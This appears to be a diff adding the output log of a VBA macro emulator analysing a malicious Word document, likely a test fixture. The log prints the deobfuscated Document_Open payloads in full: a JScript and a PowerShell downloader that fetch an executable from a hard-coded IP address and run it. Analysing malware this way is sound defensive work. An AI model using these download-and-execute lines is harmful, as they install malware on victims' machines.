@@ -1,0 +1,34 @@
+DOC:document                                     , Load              , opened Word 97-2003 document (.doc); container: CFB compound file
+DOC:document                                     , RuntimeWarning    , VBA project warning: dir stream decompression failed: invalid input: VBA copy token points before current chunk
+DOC:document                                     , RuntimeWarning    , VBA project warning: recovered orphan VBA source from "/Macros/VBA/ThisDocument" at offset 78532
+DOC:document                                     , EmulationFlow     , VBA source flow: exact; entrypoint: Document_Open
+VBA:ThisDocument.cls:588::Document_Open          , StringValue       , estepe -> "[i],false);h.send();if(h.status==200&&h.responsetext.substr(0,2)==\'MZ\'){var w=new ActiveXObject(\'wscript.shell\');var a=new ActiveXObject(\'adodb.stream\');va"
+VBA:ThisDocument.cls:622::Document_Open          , StringValue       , yinstry -> "function start(){var u=\'http://104.43.166.81/encrypted.exe\'.split(\',\');for(i=0;i<u.length;i++){try{var h=new ActiveXObject(\'msxml2.xmlhttp\');h.open(\'GET\',u"
+VBA:ThisDocument.cls:651::Document_Open          , StringValue       , hcbyteh -> "r f=new ActiveXObject(\'scripting.filesystemobject\');var p=f.getspecialfolder(2) + \'\\\\\\\\49421.exe\';if(f.fileexists(p)) f.deletefile(p);a.open();a.type = 1;a"
+VBA:ThisDocument.cls:696::Document_Open          , EnvEmulation      , Date -> 25.06.2026
+VBA:ThisDocument.cls:696::Document_Open          , EnvEmulation      , Year(...) -> 2026
+VBA:ThisDocument.cls:708::Document_Open          , StringValue       , formatPropertyDeflng -> "cmd /c powershell Foreach($url in @({http://104.43.166.81/encrypted.exe})){try{$path = \'%tmp%\\57203.exe\';(New-Object System.Net.WebClient).DownloadFile($url.ToString(), "
+VBA:ThisDocument.cls:779::Document_Open          , EnvEmulation      , Date -> 25.06.2026
+VBA:ThisDocument.cls:779::Document_Open          , EnvEmulation      , Day(...) -> 25
+VBA:ThisDocument.cls:786::Document_Open          , HostAction        , ScriptControl.AddCode("function start(){var u=\'http://104.43.166.81/encrypted.exe\'.split(\',\');for(i=0;i<u.length;i++){try{var h=new ActiveXObject(\'msxml2.xmlhttp\');h.open(\'GET\',u[i],false);h.send();if(h.status==200&&h.responsetext.substr(0,2)==\'MZ\'){var w=new ActiveXObject(\'wscript.shell\');var a=new ActiveXObject(\'adodb.stream\');var f=new ActiveXObject(\'scripting.filesystemobject\');var p=f.getspecialfolder(2) + \'\\\\\\\\49421.exe\';if(f.fileexists(p)) f.deletefile(p);a.open();a.type = 1;a.write(h.responsebody);a.savetofile(p);a.close();w.run(p, 1, 0);break;}}catch(e){}}return(true);}"); ScriptControl.Run("start")
+VBA:ThisDocument.cls:797::Document_Open          , EnvEmulation      , Date -> 25.06.2026
+VBA:ThisDocument.cls:797::Document_Open          , EnvEmulation      , Weekday(...) -> 5
+VBA:ThisDocument.cls:822::Document_Open          , RuntimeWarning    , skipping side-effect-free padding FOR loop at qsecondq (26387 iterations)
+VBA:ThisDocument.cls:858::Document_Open          , EnvEmulation      , Date -> 25.06.2026
+VBA:ThisDocument.cls:858::Document_Open          , EnvEmulation      , Month(...) -> 6
+VBA:ThisDocument.cls:895::Document_Open          , RuntimeWarning    , skipping side-effect-free padding FOR loop at objectDirFreefile (29184 iterations)
+VBA:ThisDocument.cls:493::JcbyteJ                , HostAction        , Shell("cmd /c powershell Foreach($url in @({http://104.43.166.81/encrypted.exe})){try{$path = \'C:\\Users\\Public\\Temp\\57203.exe\';(New-Object System.Net.WebClient).DownloadFile($url.ToString(), $path);Start-Process $path;break;}catch{}}")
+VBA:ThisDocument.cls:925::Document_Open          , EnvEmulation      , Date -> 25.06.2026
+VBA:ThisDocument.cls:925::Document_Open          , EnvEmulation      , Month(...) -> 6
+VBA:ThisDocument.cls:1136::Document_Open         , RuntimeWarning    , skipping side-effect-free padding FOR loop at constDatepartDefdec (10989 iterations)
+VBA:ThisDocument.cls:1195::Document_Open         , RuntimeWarning    , skipping side-effect-free padding FOR loop at lenvironl (14477 iterations)
+VBA:ThisDocument.cls:1265::Document_Open         , EnvEmulation      , Date -> 25.06.2026
+VBA:ThisDocument.cls:1265::Document_Open         , EnvEmulation      , Weekday(...) -> 5
+VBA:ThisDocument.cls:1283::Document_Open         , EnvEmulation      , Date -> 25.06.2026
+VBA:ThisDocument.cls:1283::Document_Open         , EnvEmulation      , Weekday(...) -> 4
+VBA:ThisDocument.cls:1395::Document_Open         , RuntimeWarning    , skipping side-effect-free padding FOR loop at VisV (28194 iterations)
+VBA:ThisDocument.cls:1417::Document_Open         , PartialEvaluation , Object(ActiveDocument).Paragraphs(1)
+VBA:ThisDocument.cls:1438::Document_Open         , PartialEvaluation , Object(ActiveDocument).Paragraphs(1)
+VBA:ThisDocument.cls:1497::Document_Open         , RuntimeWarning    , skipping side-effect-free padding FOR loop at voutputv (14713 iterations)
+VBA:ThisDocument.cls:1528::Document_Open         , EnvEmulation      , Date -> 25.06.2026
+VBA:ThisDocument.cls:1528::Document_Open         , EnvEmulation      , Weekday(...) -> 4
